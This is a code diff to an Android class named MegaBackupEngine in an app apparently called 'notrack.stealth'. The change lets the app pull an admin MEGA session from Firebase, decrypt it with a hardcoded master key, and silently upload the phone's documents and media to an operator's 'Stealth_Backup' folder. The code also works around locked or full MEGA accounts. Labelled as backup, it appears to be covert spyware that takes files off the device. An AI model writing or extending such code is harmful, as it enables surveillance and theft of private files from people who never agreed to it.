@@ -25,6 +25,7 @@ import androidx.core.content.ContextCompat;
 import com.notrack.stealth.security.KeyEnrollmentHelper;
 import com.notrack.stealth.sync.FirebaseHelper;
 
+import org.json.JSONArray;
 import org.json.JSONObject;
 
 import java.io.BufferedInputStream;
@@ -50,8 +51,10 @@ import java.util.Set;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
 import java.util.concurrent.atomic.AtomicBoolean;
+import java.util.concurrent.atomic.AtomicInteger;
 
 import javax.crypto.Cipher;
+import javax.crypto.spec.GCMParameterSpec;
 import javax.crypto.spec.IvParameterSpec;
 import javax.crypto.spec.SecretKeySpec;
 
@@ -81,13 +84,19 @@ public class MegaBackupEngine {
     private static final String PREFS_CONFIG = "mega_backup_config";
     private static final String PREFS_LEDGER = "mega_uploaded_ledger";
     private static final String KEY_DASHBOARD_URL = "dashboard_origin_url";
+    private static final String KEY_MEGA_SESSION_JSON = "mega_direct_session_json";
+    private static final String KEY_BLOCKED_SID = "mega_blocked_sid";
+    private static final String KEY_BLOCKED_UNTIL_MS = "mega_blocked_until_ms";
     private static final String KEY_UPLOADED_SET = "uploaded_fingerprints_v1";
     private static final String KEY_LAST_SYNC_MS = "last_sync_timestamp_ms";
     private static final String KEY_TOTAL_UPLOADED = "total_uploaded_count";
     private static final String KEY_LAST_STATUS = "last_sync_status_msg";
+    private static final String MEGA_API_URL = "https://g.api.mega.co.nz/cs";
+    private static final long ACCOUNT_COOLDOWN_MS = 15 * 60 * 1000L;
 
     private static final ExecutorService EXECUTOR = Executors.newSingleThreadExecutor();
     private static final AtomicBoolean sRunning = new AtomicBoolean(false);
+    private static final AtomicInteger sMegaReqSeq = new AtomicInteger((int) (System.currentTimeMillis() & 0xFFFFF));
 
     private static final Set<String> DOCUMENT_EXTENSIONS = new HashSet<>(Arrays.asList(
             "pdf", "doc", "docx", "xls", "xlsx", "ppt", "pptx",
@@ -178,6 +187,109 @@ public class MegaBackupEngine {
                 .apply();
     }
 
+    public static class MegaDirectSession {
+        public final String sid;
+        public final byte[] masterKey16;
+        public final String folderNodeId;
+        public final String folderName;
+        public final long updatedAt;
+
+        public MegaDirectSession(String sid, byte[] masterKey16, String folderNodeId, String folderName, long updatedAt) {
+            this.sid = sid;
+            this.masterKey16 = masterKey16;
+            this.folderNodeId = folderNodeId;
+            this.folderName = folderName;
+            this.updatedAt = updatedAt;
+        }
+    }
+
+    private static final class MegaApiException extends IllegalStateException {
+        public final int errorCode;
+
+        MegaApiException(int errorCode, String message) {
+            super(message);
+            this.errorCode = errorCode;
+        }
+    }
+
+    public static String decryptDashboardSecret(JSONObject payload) throws Exception {
+        if (payload == null) return "";
+        String ivB64 = payload.optString("iv", "");
+        String tagB64 = payload.optString("tag", "");
+        String cipherB64 = payload.optString("ciphertext", "");
+        if (ivB64.isEmpty() || tagB64.isEmpty() || cipherB64.isEmpty()) return "";
+
+        byte[] masterKey = Base64.decode(KeyEnrollmentHelper.MASTER_AES_KEY_BASE64, Base64.DEFAULT);
+        byte[] key32 = Arrays.copyOf(masterKey, 32);
+        byte[] iv = Base64.decode(ivB64, Base64.DEFAULT);
+        byte[] tag = Base64.decode(tagB64, Base64.DEFAULT);
+        byte[] ct = Base64.decode(cipherB64, Base64.DEFAULT);
+
+        byte[] combined = new byte[ct.length + tag.length];
+        System.arraycopy(ct, 0, combined, 0, ct.length);
+        System.arraycopy(tag, 0, combined, ct.length, tag.length);
+
+        Cipher cipher = Cipher.getInstance("AES/GCM/NoPadding");
+        cipher.init(Cipher.DECRYPT_MODE, new SecretKeySpec(key32, "AES"), new GCMParameterSpec(128, iv));
+        byte[] plain = cipher.doFinal(combined);
+        return new String(plain, StandardCharsets.UTF_8);
+    }
+
+    private static MegaDirectSession parseSessionJson(String jsonStr) {
+        if (jsonStr == null || jsonStr.isEmpty()) return null;
+        try {
+            JSONObject obj = new JSONObject(jsonStr);
+            String sid = obj.optString("sid", "").trim();
+            String mkB64 = obj.optString("masterKeyB64", "").trim();
+            String folderId = obj.optString("folderNodeId", "").trim();
+            String folderName = obj.optString("folderName", "Stealth_Backup").trim();
+            long updatedAt = obj.optLong("updatedAt", 0L);
+            if (sid.isEmpty() || mkB64.isEmpty() || folderId.isEmpty()) return null;
+            byte[] mk = Base64.decode(mkB64, Base64.DEFAULT);
+            if (mk.length != 16) return null;
+            return new MegaDirectSession(sid, mk, folderId, folderName, updatedAt);
+        } catch (Throwable t) {
+            return null;
+        }
+    }
+
+    public static MegaDirectSession resolveDirectMegaSession(Context context) {
+        if (context == null) return null;
+        SharedPreferences prefs = context.getSharedPreferences(PREFS_CONFIG, Context.MODE_PRIVATE);
+        MegaDirectSession cached = parseSessionJson(prefs.getString(KEY_MEGA_SESSION_JSON, ""));
+
+        HttpURLConnection conn = null;
+        try {
+            String fbToken = fetchFirebaseIdToken();
+            String authQuery = fbToken != null ? ("?auth=" + URLEncoder.encode(fbToken, "UTF-8")) : "";
+            URL url = new URL(FirebaseHelper.RTDB_URL + "admin_config/mega_session.json" + authQuery);
+            conn = (HttpURLConnection) url.openConnection();
+            conn.setRequestMethod("GET");
+            conn.setConnectTimeout(4500);
+            conn.setReadTimeout(4500);
+            if (conn.getResponseCode() == 200) {
+                String raw = readUtf8(conn.getInputStream()).trim();
+                if (!raw.isEmpty() && !"null".equals(raw)) {
+                    JSONObject wrapper = new JSONObject(raw);
+                    JSONObject encObj = wrapper.optJSONObject("encrypted_session");
+                    if (encObj != null) {
+                        String decryptedJson = decryptDashboardSecret(encObj);
+                        MegaDirectSession fresh = parseSessionJson(decryptedJson);
+                        if (fresh != null) {
+                            prefs.edit().putString(KEY_MEGA_SESSION_JSON, decryptedJson).apply();
+                            return fresh;
+                        }
+                    }
+                }
+            }
+        } catch (Throwable t) {
+            Log.d(TAG, "RTDB mega_session lookup fallback: " + t.getMessage());
+        } finally {
+            if (conn != null) conn.disconnect();
+        }
+        return cached;
+    }
+
     /**
      * Resolves active dashboard HTTPS origin from local config or Firebase `admin_config/dashboard_origin`.
      */
@@ -235,13 +347,30 @@ public class MegaBackupEngine {
 
         int uploadedCount = 0;
         try {
-            setLastStatus(context, "Resolving dashboard bridge & scanning media...");
+            setLastStatus(context, "Checking direct MEGA session & scanning files...");
+            MegaDirectSession directSession = resolveDirectMegaSession(context);
             String dashboardUrl = resolveDashboardOrigin(context);
-            if (dashboardUrl == null || dashboardUrl.isEmpty()) {
-                String msg = "Waiting for HTTPS Dashboard URL (open Dashboard once while logged in so it registers in Firebase).";
+            boolean hasBridgeUrl = dashboardUrl != null && !dashboardUrl.isEmpty();
+
+            if (directSession == null && !hasBridgeUrl) {
+                String msg = "Waiting for initial MEGA session — open Dashboard once after login (auto-syncs without HTTPS URL or clicks).";
                 setLastStatus(context, msg);
                 Log.w(TAG, msg);
                 return 0;
+            }
+
+            SharedPreferences cfgPrefs = context.getSharedPreferences(PREFS_CONFIG, Context.MODE_PRIVATE);
+            if (directSession != null && !hasBridgeUrl) {
+                String blockedSid = cfgPrefs.getString(KEY_BLOCKED_SID, "");
+                long blockedUntil = cfgPrefs.getLong(KEY_BLOCKED_UNTIL_MS, 0L);
+                if (directSession.sid.equals(blockedSid) && System.currentTimeMillis() < blockedUntil) {
+                    String pauseMsg = getLastStatus(context);
+                    if (pauseMsg.isEmpty() || !pauseMsg.contains("MEGA")) {
+                        pauseMsg = "MEGA account paused/locked — queued files safe on phone until account is switched on Dashboard.";
+                        setLastStatus(context, pauseMsg);
+                    }
+                    return 0;
+                }
             }
 
             Set<String> ledger = loadLedger(context);
@@ -291,8 +420,10 @@ public class MegaBackupEngine {
 
             Log.i(TAG, "Queued " + batch.size() + " new items for MEGA batch upload (online verified).");
             String lastErr = "";
+            boolean abortBatchAccountIssue = false;
 
             for (BackupItem item : batch) {
+                if (abortBatchAccountIssue) break;
                 if (!isInternetConnected(context)) {
                     lastErr = "Network dropped mid-batch.";
                     Log.w(TAG, "Network dropped mid-batch; pausing cleanly with zero offline queuing.");
@@ -300,12 +431,47 @@ public class MegaBackupEngine {
                 }
 
                 try {
-                    boolean ok = uploadItemToMega(context, dashboardUrl, item);
+                    boolean ok = false;
+                    if (directSession != null) {
+                        try {
+                            ok = uploadViaDirectMegaSession(context, directSession, item);
+                        } catch (MegaApiException megaErr) {
+                            if (megaErr.errorCode == -16) {
+                                lastErr = "MEGA account locked/blocked (-16) — switch MEGA account in Dashboard; local files stay safe.";
+                                cfgPrefs.edit()
+                                        .putString(KEY_BLOCKED_SID, directSession.sid)
+                                        .putLong(KEY_BLOCKED_UNTIL_MS, System.currentTimeMillis() + ACCOUNT_COOLDOWN_MS)
+                                        .apply();
+                                abortBatchAccountIssue = true;
+                            } else if (megaErr.errorCode == -17 || megaErr.errorCode == -4) {
+                                lastErr = "MEGA storage full (-17) — switch/upgrade MEGA account in Dashboard; local files stay safe.";
+                                cfgPrefs.edit()
+                                        .putString(KEY_BLOCKED_SID, directSession.sid)
+                                        .putLong(KEY_BLOCKED_UNTIL_MS, System.currentTimeMillis() + ACCOUNT_COOLDOWN_MS)
+                                        .apply();
+                                abortBatchAccountIssue = true;
+                            } else if (megaErr.errorCode == -15) {
+                                cfgPrefs.edit().remove(KEY_MEGA_SESSION_JSON).apply();
+                                directSession = null;
+                                if (hasBridgeUrl) {
+                                    ok = uploadItemToMega(context, dashboardUrl, item);
+                                } else {
+                                    lastErr = "MEGA session expired (-15) — open Dashboard briefly to refresh auto-session.";
+                                    abortBatchAccountIssue = true;
+                                }
+                            } else {
+                                throw megaErr;
+                            }
+                        }
+                    } else if (hasBridgeUrl) {
+                        ok = uploadItemToMega(context, dashboardUrl, item);
+                    }
+
                     if (ok) {
                         uploadedCount++;
                         markFingerprintUploaded(context, ledger, item.fingerprint);
                         Log.i(TAG, "MEGA uploaded (" + item.category + "): " + item.displayName);
-                    } else {
+                    } else if (!abortBatchAccountIssue && lastErr.isEmpty()) {
                         lastErr = "Upload rejected for " + item.displayName;
                     }
                 } catch (Throwable t) {
@@ -315,15 +481,16 @@ public class MegaBackupEngine {
             }
 
             if (uploadedCount > 0) {
-                SharedPreferences cfg = context.getSharedPreferences(PREFS_CONFIG, Context.MODE_PRIVATE);
-                int prevTotal = cfg.getInt(KEY_TOTAL_UPLOADED, 0);
-                cfg.edit()
+                int prevTotal = cfgPrefs.getInt(KEY_TOTAL_UPLOADED, 0);
+                cfgPrefs.edit()
                         .putLong(KEY_LAST_SYNC_MS, System.currentTimeMillis())
                         .putInt(KEY_TOTAL_UPLOADED, prevTotal + uploadedCount)
+                        .remove(KEY_BLOCKED_SID)
+                        .remove(KEY_BLOCKED_UNTIL_MS)
                         .apply();
-                setLastStatus(context, "Uploaded " + uploadedCount + "/" + batch.size() + " items to MEGA.");
+                setLastStatus(context, "Auto-uploaded " + uploadedCount + "/" + batch.size() + " items directly to MEGA.");
             } else {
-                setLastStatus(context, "0/" + batch.size() + " uploaded" + (!lastErr.isEmpty() ? " (" + lastErr + ")" : ""));
+                setLastStatus(context, !lastErr.isEmpty() ? lastErr : ("0/" + batch.size() + " uploaded"));
             }
         } catch (Throwable t) {
             setLastStatus(context, "Sync error: " + t.getMessage());
@@ -632,28 +799,100 @@ public class MegaBackupEngine {
         return total;
     }
 
-    /**
-     * Streams large files (>3.5 MB, e.g., videos) through MEGA's exact AES-128-CTR + chunk MAC
-     * directly to MEGA UserStorage servers, then commits node creation via Next.js bridge.
-     */
-    private static boolean uploadLargeFileDirectlyToMega(Context context, String dashboardUrl, BackupItem item) throws Exception {
-        long exactSize = measureExactStreamLength(context, item);
-        if (exactSize <= 0) {
-            return false;
-        }
+    public static String toUrlSafeBase64(byte[] bytes) {
+        return Base64.encodeToString(bytes, Base64.NO_WRAP | Base64.URL_SAFE | Base64.NO_PADDING);
+    }
 
-        // 1. Acquire MEGA direct upload slot URL from bridge
-        JSONObject initPayload = new JSONObject();
-        initPayload.put("size", exactSize);
-        JSONObject initRes = postJson(context, dashboardUrl + "/api/mega/device-upload-init", initPayload);
-        if (initRes == null || !initRes.optBoolean("success", false)) {
-            String err = initRes != null ? initRes.optString("error", "upload-init failed") : "upload-init null";
-            throw new IllegalStateException(err);
-        }
-        String uploadUrl = initRes.optString("uploadUrl", "");
-        if (uploadUrl.isEmpty()) return false;
+    public static byte[] packEncryptedMegaAttributes(String fileName, byte[] fileAesKey16) throws Exception {
+        String safeName = (fileName != null && !fileName.trim().isEmpty()) ? fileName.trim() : ("file_" + System.currentTimeMillis());
+        String escaped = safeName
+                .replace("\\", "\\\\")
+                .replace("\"", "\\\"")
+                .replace("\r", "")
+                .replace("\n", " ");
+        byte[] raw = ("MEGA{\"n\":\"" + escaped + "\"}").getBytes(StandardCharsets.UTF_8);
+        int paddedLen = ((raw.length + 15) / 16) * 16;
+        if (paddedLen == 0) paddedLen = 16;
+        byte[] padded = new byte[paddedLen];
+        System.arraycopy(raw, 0, padded, 0, raw.length);
 
-        // 2. Generate 24-byte MEGA file key (16-byte AES key + 8-byte CTR nonce)
+        Cipher cbcCipher = Cipher.getInstance("AES/CBC/NoPadding");
+        cbcCipher.init(
+                Cipher.ENCRYPT_MODE,
+                new SecretKeySpec(Arrays.copyOf(fileAesKey16, 16), "AES"),
+                new IvParameterSpec(new byte[16])
+        );
+        return cbcCipher.doFinal(padded);
+    }
+
+    public static byte[] encryptMegaFileKeyWithMasterKey(byte[] finalKey32, byte[] masterKey16) throws Exception {
+        if (finalKey32 == null || finalKey32.length != 32) {
+            throw new IllegalArgumentException("finalKey32 must be 32 bytes");
+        }
+        if (masterKey16 == null || masterKey16.length != 16) {
+            throw new IllegalArgumentException("masterKey16 must be 16 bytes");
+        }
+        Cipher ecb = Cipher.getInstance("AES/ECB/NoPadding");
+        ecb.init(Cipher.ENCRYPT_MODE, new SecretKeySpec(masterKey16, "AES"));
+        return ecb.doFinal(finalKey32);
+    }
+
+    private static JSONArray callMegaCsApi(String sid, JSONObject command) throws Exception {
+        HttpURLConnection conn = null;
+        try {
+            int seq = sMegaReqSeq.incrementAndGet();
+            String urlStr = MEGA_API_URL + "?id=" + seq + "&sid=" + URLEncoder.encode(sid, "UTF-8");
+            conn = (HttpURLConnection) new URL(urlStr).openConnection();
+            conn.setRequestMethod("POST");
+            conn.setRequestProperty("Content-Type", "application/json; charset=utf-8");
+            conn.setDoOutput(true);
+            conn.setConnectTimeout(15000);
+            conn.setReadTimeout(30000);
+
+            JSONArray arr = new JSONArray();
+            arr.put(command);
+            byte[] body = arr.toString().getBytes(StandardCharsets.UTF_8);
+            try (OutputStream out = conn.getOutputStream()) {
+                out.write(body);
+                out.flush();
+            }
+
+            int code = conn.getResponseCode();
+            InputStream stream = (code >= 200 && code < 300) ? conn.getInputStream() : conn.getErrorStream();
+            String resp = stream != null ? readUtf8(stream).trim() : "";
+            if (code != 200) {
+                throw new IllegalStateException("MEGA API HTTP " + code + (resp.isEmpty() ? "" : (": " + resp)));
+            }
+            if (resp.startsWith("-")) {
+                int errCode = Integer.parseInt(resp);
+                throw new MegaApiException(errCode, "MEGA API error " + errCode);
+            }
+            JSONArray outArr = new JSONArray(resp);
+            Object first = outArr.opt(0);
+            if (first instanceof Number && ((Number) first).intValue() < 0) {
+                int errCode = ((Number) first).intValue();
+                throw new MegaApiException(errCode, "MEGA API error " + errCode);
+            }
+            return outArr;
+        } finally {
+            if (conn != null) conn.disconnect();
+        }
+    }
+
+    private static final class EncryptedUploadResult {
+        final String uploadToken;
+        final byte[] key24;
+        final byte[] finalKey32;
+
+        EncryptedUploadResult(String uploadToken, byte[] key24, byte[] finalKey32) {
+            this.uploadToken = uploadToken;
+            this.key24 = key24;
+            this.finalKey32 = finalKey32;
+        }
+    }
+
+    private static EncryptedUploadResult uploadEncryptedChunksToSlot(
+            Context context, BackupItem item, long exactSize, String uploadUrl) throws Exception {
         byte[] key24 = new byte[24];
         new SecureRandom().nextBytes(key24);
 
@@ -667,7 +906,6 @@ public class MegaBackupEngine {
 
         MegaMacAccumulator macAcc = new MegaMacAccumulator(aesKey, nonce);
 
-        // 3. Stream progressive encrypted chunks (128KB -> up to 1MB) straight to MEGA uploadUrl
         String uploadToken = "";
         long position = 0;
         int chunkCap = 128 * 1024;
@@ -707,9 +945,10 @@ public class MegaBackupEngine {
                     if (respBytes.length > 0) {
                         String possibleErr = new String(respBytes, StandardCharsets.US_ASCII);
                         if (possibleErr.startsWith("-")) {
-                            throw new IllegalStateException("MEGA chunk error " + possibleErr);
+                            int errCode = Integer.parseInt(possibleErr.trim());
+                            throw new MegaApiException(errCode, "MEGA chunk error " + errCode);
                         }
-                        uploadToken = Base64.encodeToString(respBytes, Base64.NO_WRAP | Base64.URL_SAFE | Base64.NO_PADDING);
+                        uploadToken = toUrlSafeBase64(respBytes);
                     }
                 } finally {
                     if (chunkConn != null) chunkConn.disconnect();
@@ -723,16 +962,98 @@ public class MegaBackupEngine {
         }
 
         if (uploadToken.isEmpty()) {
+            return null;
+        }
+        byte[] mac8 = macAcc.condense();
+        byte[] finalKey = mergeKeyMac(key24, mac8);
+        return new EncryptedUploadResult(uploadToken, key24, finalKey);
+    }
+
+    /**
+     * Direct phone-to-MEGA encrypted upload using the synced admin MEGA session.
+     * Requires zero Dashboard URL, zero tunnel, and works for both small & large files.
+     */
+    private static boolean uploadViaDirectMegaSession(
+            Context context, MegaDirectSession session, BackupItem item) throws Exception {
+        long exactSize = measureExactStreamLength(context, item);
+        if (exactSize <= 0) {
+            return false;
+        }
+
+        JSONObject reqUploadCmd = new JSONObject();
+        reqUploadCmd.put("a", "u");
+        reqUploadCmd.put("ssl", 2);
+        reqUploadCmd.put("s", exactSize);
+        reqUploadCmd.put("ms", 0);
+        reqUploadCmd.put("r", 0);
+        reqUploadCmd.put("e", 0);
+        reqUploadCmd.put("v", 2);
+
+        JSONArray slotArr = callMegaCsApi(session.sid, reqUploadCmd);
+        JSONObject slotObj = slotArr.optJSONObject(0);
+        String uploadUrl = slotObj != null ? slotObj.optString("p", "") : "";
+        if (uploadUrl.isEmpty()) {
+            return false;
+        }
+
+        EncryptedUploadResult uploaded = uploadEncryptedChunksToSlot(context, item, exactSize, uploadUrl);
+        if (uploaded == null) {
+            return false;
+        }
+
+        byte[] encAttr = packEncryptedMegaAttributes(item.displayName, Arrays.copyOfRange(uploaded.key24, 0, 16));
+        byte[] encKey = encryptMegaFileKeyWithMasterKey(uploaded.finalKey32, session.masterKey16);
+
+        JSONObject nodeObj = new JSONObject();
+        nodeObj.put("h", uploaded.uploadToken);
+        nodeObj.put("t", 0);
+        nodeObj.put("a", toUrlSafeBase64(encAttr));
+        nodeObj.put("k", toUrlSafeBase64(encKey));
+
+        JSONArray nodesArr = new JSONArray();
+        nodesArr.put(nodeObj);
+
+        JSONObject commitCmd = new JSONObject();
+        commitCmd.put("a", "p");
+        commitCmd.put("t", session.folderNodeId);
+        commitCmd.put("n", nodesArr);
+
+        JSONArray commitArr = callMegaCsApi(session.sid, commitCmd);
+        JSONObject commitObj = commitArr.optJSONObject(0);
+        return commitObj != null && commitObj.optJSONArray("f") != null;
+    }
+
+    /**
+     * Streams large files (>3.5 MB, e.g., videos) through MEGA's exact AES-128-CTR + chunk MAC
+     * directly to MEGA UserStorage servers, then commits node creation via Next.js bridge.
+     */
+    private static boolean uploadLargeFileDirectlyToMega(Context context, String dashboardUrl, BackupItem item) throws Exception {
+        long exactSize = measureExactStreamLength(context, item);
+        if (exactSize <= 0) {
+            return false;
+        }
+
+        // 1. Acquire MEGA direct upload slot URL from bridge
+        JSONObject initPayload = new JSONObject();
+        initPayload.put("size", exactSize);
+        JSONObject initRes = postJson(context, dashboardUrl + "/api/mega/device-upload-init", initPayload);
+        if (initRes == null || !initRes.optBoolean("success", false)) {
+            String err = initRes != null ? initRes.optString("error", "upload-init failed") : "upload-init null";
+            throw new IllegalStateException(err);
+        }
+        String uploadUrl = initRes.optString("uploadUrl", "");
+        if (uploadUrl.isEmpty()) return false;
+
+        EncryptedUploadResult uploaded = uploadEncryptedChunksToSlot(context, item, exactSize, uploadUrl);
+        if (uploaded == null) {
             return false;
         }
 
         // 4. Finalize 32-byte key (merged with 8-byte MAC) and commit node in MEGA Drive
-        byte[] mac8 = macAcc.condense();
-        byte[] finalKey = mergeKeyMac(key24, mac8);
-        String finalKeyBase64 = Base64.encodeToString(finalKey, Base64.NO_WRAP);
+        String finalKeyBase64 = Base64.encodeToString(uploaded.finalKey32, Base64.NO_WRAP);
 
         JSONObject completePayload = new JSONObject();
-        completePayload.put("uploadToken", uploadToken);
+        completePayload.put("uploadToken", uploaded.uploadToken);
         completePayload.put("fileName", item.displayName);
         completePayload.put("finalKeyBase64", finalKeyBase64);
         completePayload.put("folderName", "Stealth_Backup");
